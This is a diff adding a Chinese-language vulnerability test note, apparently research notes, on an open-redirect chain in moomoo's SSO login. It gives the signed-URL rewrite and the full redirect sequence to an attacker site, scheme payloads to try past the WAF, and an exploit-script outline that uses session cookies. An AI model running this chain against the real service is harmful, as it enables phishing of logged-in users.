@@ -1,0 +1,13 @@
+实测目标（2026-11-05，任务 #20）：
+  1) 匿名 GET https://openaccount.sg.moomoo.com/setup-page/index → 302 passport，target 内含 broker_id=1008&broker_id_sig=<64字符>。
+  2) 保留签名，改写 path+query：
+     target = https://openaccount.sg.moomoo.com/setup-page/android-file-preview?url=<外部站>&broker_id=1008&broker_id_sig=<同上>
+  3) 已登录会话 GET https://passport.moomoo.com/?target=<改后target>&type=login&lang=en-us
+     → 302 jump.moomoo.com/site/common-jump?target=...&jump_sig=...&uid=<uid>&device_id=...
+     → 302 openaccount.sg/.../android-file-preview?url=<外部站>&lang=en-us
+     → 302 https://<外部站>/#&encrypted=undefined（落地攻击者站 200）
+判据/要点：
+  - 签名是否绑路径：同签名改写 path+query 后，passport 与 jump 两层都接受并原样透传，即只绑 broker_id/uid。
+  - jump 服务会剥离 jump_sig/uid/device_id，最终落地 URL 不含 SSO 材料；干净会话重放 jump URL 返回 500（绑定 passport 会话/设备，非 bearer 票据）→ 只能做钓鱼式登录后跳转，不构成账号接管。
+  - 若下游路由还反射自定义 scheme，先测 intent://、futu://、//；javascript: 常被 WAF 拦。intent:// 在 Android 浏览器可触发外部 intent。
+利用脚本骨架：requests 会话携带 passport Cookie（super_sig/p_login_uid/EGG_SESS），allow_redirects=False 逐跳打印 Location 即可。
